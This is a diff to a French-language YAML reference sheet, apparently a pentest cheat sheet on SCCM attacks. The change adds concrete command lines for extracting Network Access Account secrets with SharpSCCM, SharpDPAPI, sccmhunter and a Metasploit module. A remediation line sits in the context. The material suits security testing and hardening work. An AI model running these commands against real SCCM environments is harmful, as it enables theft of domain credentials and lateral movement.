@@ -30,6 +30,7 @@ sections:
       - "**Parade** : supprimer le NAA (certificat client / PKI HTTP(S)), pas de secret dans les variables."
   - titre: Outils
     points:
-      - "`SharpSCCM get secrets`"
-      - "`SharpDPAPI secrets`"
-      - "`sccmwtf` (xpn) — extraction NAA"
+
+      - "`SharpSCCM.exe get secrets` (= `get naa`) depuis un client avec son compte machine — lit la stratégie et le secret NAA ; `get secrets -r nouveauposte -u 'pc01$' -p <mdp>` avec les identifiants d'un compte enregistré."
+      - "Local, en SYSTEM : `SharpSCCM.exe local secrets -m wmi` (ou `-m disk`) — la `PolicySecrets` NAA dans `root\\ccm\\policy\\machine\\actualconfig` ; SharpDPAPI n'a pas de sous-commande `secrets` : `SharpDPAPI.exe machinetriage /pvk:key.pvk` pour les blobs voisins."
+      - "`sccmhunter.py smb -u administrateur -p motdepasse -d domaine.lab -dc-ip 10.0.0.10 -save` collecte les secrets de stratégie sur les clients ; Metasploit `auxiliary/admin/sccm/get_naa_credentials`."
